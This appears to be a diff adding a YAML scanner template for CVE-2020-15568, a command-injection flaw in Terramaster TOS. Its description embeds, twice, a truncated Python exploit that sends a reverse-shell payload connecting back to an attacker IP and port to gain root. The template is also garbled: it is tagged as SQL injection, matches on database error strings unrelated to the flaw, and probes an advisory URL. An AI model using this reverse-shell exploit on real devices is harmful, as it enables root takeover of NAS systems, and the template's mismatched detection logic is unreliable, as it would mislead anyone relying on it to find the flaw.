@@ -1,0 +1,119 @@
+Id:
+VulnIde: 'vuln-Tss-5527'
+Name: 'CVE-2020-15568-Terramaster TOS 操作系统命令注入漏洞'
+CVEId: 'CVE-2020-15568'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ssd-advisory-terramaster-os-exportuser-php-remote-code-execution/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-15568-Terramaster TOS 操作系统命令注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2020-15568%3Cbr%3E
+  用于UTE-2020-15568的快速简单的Pod。%3C/p%3E
+  %3Cp%3E未测试，但在此处找到的信息已删除：https://ssd-disclosure.com/ssd-advisory-terramaster-os-exportuser-php-remote-code-execution/%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  import requests, sys
+  # CVE-2020-15568
+  # https://ssd-disclosure.com/ssd-advisory-terramaster-os-exportuser-php-remote-code-execution/
+  # eg: http://{target}/include/exportUser.php?type=3&cla=application&fun=exec&opt={cmd}
+  # The request forces exportUser.php to create a new instance of “application” class and call it’s public method “exec” to execute code as root.
+  def main():
+   if len(sys.argv) != 4:
+    print("(+) Usage %s <target IP> <attacker IP> <attacker port>" % sys.argv[0])
+    sys.exit(1)
+   target = sys.argv[1]
+   attackerIP = sys.argv[2]
+   attackerPort = sys.argv[3]
+   # Classic python rev shell
+   # May need to change depending on what is available on the system.
+   payload = "python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"%s\",%s));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn(\"/bin/sh\")'" % (attackerIP, attackerPort)
+   exploitURL = 'http://%s/include/exportUser.php?type=3&cla=application&fun=exec&
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9528）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109528
+  https://github.com/n0bugz/CVE-2020-15568
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-15568-Terramaster TOS 操作系统命令注入漏洞
+    Description: |
+      【语料描述】CVE-2020-15568-Terramaster TOS 操作系统命令注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2020-15568%3Cbr%3E
+      用于UTE-2020-15568的快速简单的Pod。%3C/p%3E
+      %3Cp%3E未测试，但在此处找到的信息已删除：https://ssd-disclosure.com/ssd-advisory-terramaster-os-exportuser-php-remote-code-execution/%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      import requests, sys
+      # CVE-2020-15568
+      # https://ssd-disclosure.com/ssd-advisory-terramaster-os-exportuser-php-remote-code-execution/
+      # eg: http://{target}/include/exportUser.php?type=3&cla=application&fun=exec&opt={cmd}
+      # The request forces exportUser.php to create a new instance of “application” class and call it’s public method “exec” to execute code as root.
+      def main():
+       if len(sys.argv) != 4:
+        print("(+) Usage %s <target IP> <attacker IP> <attacker port>" % sys.argv[0])
+        sys.exit(1)
+       target = sys.argv[1]
+       attackerIP = sys.argv[2]
+       attackerPort = sys.argv[3]
+       # Classic python rev shell
+       # May need to change depending on what is available on the system.
+       payload = "python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"%s\",%s));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn(\"/bin/sh\")'" % (attackerIP, attackerPort)
+       exploitURL = 'http://%s/include/exportUser.php?type=3&cla=application&fun=exec&
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9528）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9528)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9528). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
